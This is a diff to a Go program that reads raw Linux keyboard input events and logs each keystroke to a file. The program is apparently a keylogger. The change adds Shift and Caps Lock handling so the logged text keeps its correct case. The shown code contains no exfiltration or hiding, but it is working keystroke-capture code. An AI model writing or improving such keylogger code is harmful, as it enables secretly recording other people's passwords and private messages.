@@ -19,6 +19,9 @@ func newInputEvent() *inputEvent {
 	return &inputEvent{}
 }
 
+var shiftPressed bool = false
+var capsLockActive bool = false
+
 // findKeyboardEvent sucht automatisch das richtige Keyboard-Event (inshallah)
 func findKeyboardEvent() (string, error) {
 	basePath := "/dev/input/by-path"
@@ -90,7 +93,7 @@ func main() {
 			ie.inputCode = int(binary.LittleEndian.Uint16(b1[18:20]))
 			ie.inputValue = int(binary.LittleEndian.Uint32(b1[20:24]))
 
-			if ie.inputType == 1 && ie.inputValue == 1 {
+			if ie.inputType == 1 {
 				data <- *ie
 			}
 		}
@@ -101,17 +104,45 @@ func main() {
 		for {
 			keylog := <-data
 			key := codes[keylog.inputCode]
-			if key == "ENTER" {
-				_, _ = logFile.WriteString("\n")
-				fmt.Println()
-			} else if key == "SPACE" {
-				_, _ = logFile.WriteString(" ")
-				fmt.Print(" ")
-			} else {
-				_, _ = logFile.WriteString(key)
-				fmt.Print(key)
+
+			if key == "LEFTSHIFT" || key == "RIGHTSHIFT" {
+				if keylog.inputValue == 1 {
+					shiftPressed = true
+				} else if keylog.inputValue == 0 {
+					shiftPressed = false
+				}
+				continue
 			}
-			_ = logFile.Sync()
+			if key == "CAPSLOCK" {
+				fmt.Println(keylog.inputValue)
+				if keylog.inputValue == 1 {
+					capsLockActive = !capsLockActive
+					continue
+				}
+			}
+
+			if keylog.inputValue > 0 {
+				isUpper := shiftPressed == !capsLockActive
+
+				if key == "ENTER" {
+					_, _ = logFile.WriteString("\n")
+					fmt.Println()
+				} else if key == "SPACE" {
+					_, _ = logFile.WriteString(" ")
+					fmt.Print(" ")
+				} else {
+					char := key
+					fmt.Println(isUpper)
+					if isUpper {
+						char = strings.ToUpper(char)
+					} else {
+						char = strings.ToLower(char)
+					}
+					_, _ = logFile.WriteString(char)
+					fmt.Print(char)
+				}
+				_ = logFile.Sync()
+			}
 		}
 	}()
 
